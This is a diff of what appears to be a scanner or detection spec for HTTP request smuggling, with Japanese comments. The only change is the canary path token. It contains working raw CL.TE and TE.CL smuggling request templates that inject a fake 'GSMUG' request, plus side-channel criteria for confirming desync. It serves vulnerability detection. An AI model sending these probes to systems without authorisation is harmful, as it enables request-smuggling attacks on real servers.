@@ -10,14 +10,14 @@ description: HTTP Request Smuggling (CL.TE / TE.CL / TE.TE / CL.0 / H2.CL / H2.T
 
 ```json
 {
-  "canary_path": "/_smug_bbsm9c/probe",
+  "canary_path": "/_smug_nzsm9c/probe",
   "baseline": {
-    "request": {"method": "GET", "url": "/_smug_bbsm9c/probe"},
+    "request": {"method": "GET", "url": "/_smug_nzsm9c/probe"},
     "response": {"status": 404, "timing_ms": 120}
   },
   "cl_te_probe": {
     "description": "Content-Length を front-end が、Transfer-Encoding: chunked を back-end が見る",
-    "raw_request": "POST / HTTP/1.1\r\nHost: target.com\r\nContent-Length: 13\r\nTransfer-Encoding: chunked\r\n\r\n0\r\n\r\nGSMUG /_smug_bbsm9c HTTP/1.1\r\nX: ",
+    "raw_request": "POST / HTTP/1.1\r\nHost: target.com\r\nContent-Length: 13\r\nTransfer-Encoding: chunked\r\n\r\n0\r\n\r\nGSMUG /_smug_nzsm9c HTTP/1.1\r\nX: ",
     "response": {"status": 200},
     "side_channel_observation": {
       "next_request_status": 405,
@@ -26,7 +26,7 @@ description: HTTP Request Smuggling (CL.TE / TE.CL / TE.TE / CL.0 / H2.CL / H2.T
   },
   "te_cl_probe": {
     "description": "Transfer-Encoding を front が、Content-Length を back が見る",
-    "raw_request": "POST / HTTP/1.1\r\nHost: target.com\r\nContent-Length: 4\r\nTransfer-Encoding: chunked\r\n\r\n12\r\nGSMUG /_smug_bbsm9c HTTP/1.1\r\nX: x\r\n0\r\n\r\n",
+    "raw_request": "POST / HTTP/1.1\r\nHost: target.com\r\nContent-Length: 4\r\nTransfer-Encoding: chunked\r\n\r\n12\r\nGSMUG /_smug_nzsm9c HTTP/1.1\r\nX: x\r\n0\r\n\r\n",
     "response": {"status": 200},
     "side_channel_observation": {"next_request_status": 405}
   },
@@ -57,7 +57,7 @@ description: HTTP Request Smuggling (CL.TE / TE.CL / TE.TE / CL.0 / H2.CL / H2.T
 - **evaluator**: `http_status` (side channel)
 - **criterion**:
   - smuggling probe 直後の **別 connection** からの GET `/` が 405 Method Not Allowed
-  - OR canary path (`/_smug_bbsm9c/probe`) が前回の baseline では 404 だったが smuggle 後 200 / 503 など別 status
+  - OR canary path (`/_smug_nzsm9c/probe`) が前回の baseline では 404 だったが smuggle 後 200 / 503 など別 status
 - **false_positive_guards**:
   - 連続 5 リクエストで status が flip-flop しないこと (random 405 を排除)
   - 同じシーケンスを 3 回再現
